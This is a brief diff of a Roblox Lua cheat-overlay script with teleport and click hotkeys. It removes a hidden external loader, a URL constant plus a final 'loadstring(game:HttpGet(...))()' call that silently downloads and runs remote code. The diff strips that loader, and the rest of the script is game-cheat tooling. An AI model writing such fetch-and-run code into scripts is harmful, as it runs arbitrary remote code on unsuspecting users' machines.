@@ -15,7 +15,6 @@ local HUB_NAME = "NOTHING"
 local LOGO_TEXT = "O"
 local TOGGLE_OVERLAY_KEY = Enum.KeyCode.Z
 local TELEPORT_CLICK_KEY = Enum.KeyCode.R
-local EXTERNAL_URL = "https://api.jnkie.com/api/v1/luascripts/public/8f73c585679d3d6aa7fcc0f3bcac84dc72b1328989eacb2cef66e9b7f34af379/download"
 
 local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
 local OUR_GUI_NAME = "NothingOverlayGui"
@@ -766,9 +765,4 @@ UserInputService.InputBegan:Connect(function(input, gp)
 	elseif input.KeyCode == TELEPORT_CLICK_KEY then
 		TriggerTeleportAndSingleClick()
 	end
-end)
-
--- Run external loadstring
-pcall(function()
-	loadstring(game:HttpGet(EXTERNAL_URL))()
 end)
